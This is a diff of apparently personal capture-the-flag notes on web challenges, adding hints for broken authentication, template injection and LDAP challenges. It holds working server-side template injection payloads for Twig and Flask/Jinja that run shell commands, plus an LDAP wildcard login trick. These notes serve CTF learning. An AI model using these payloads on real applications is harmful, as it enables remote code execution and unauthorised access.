@@ -42,11 +42,27 @@
 
 ---- 
 
+### Broken authentication 
+
+1. Baby auth 
+
+    AAA 
+
+2. Armaxis 
+
+    BBB 
+
+---- 
+
 ### Template injections 
 
 1. Baby bonechewercon 
 
     Source code given => see Twig => try `{{['cat /flag']|filter('system')}}`. 
+
+2. Templated 
+
+    Page shows Flask Jinja => try `{{config.__class__.__init__.__globals__['os'].popen('cat flag.txt').read()}}`. 
 
 ---- 
 
@@ -72,36 +88,20 @@
 
 ---- 
 
-Baby auth 
-
-
-
----- 
-
 Only Hacks 
 
 
 
 ---- 
 
-Armaxis 
+### Random challenges 
 
+1. Phonebook 
 
+    See "workstation" => maybe **LDAP** => try logging in with "*" and also in search boxes etc. 
 
----- 
+    See [python exploit](https://medium.com/@riy4z/htb-phonebook-26c82c13c96d) used to brute force password. 
 
-Templated 
-
-
-
----- 
-
-Phonebook 
-
-
-
----- 
-
-#### Addition => Coding challenge rather than Web challenge. 
+2. Addition => Coding challenge rather than Web challenge. 
 
 ---- 
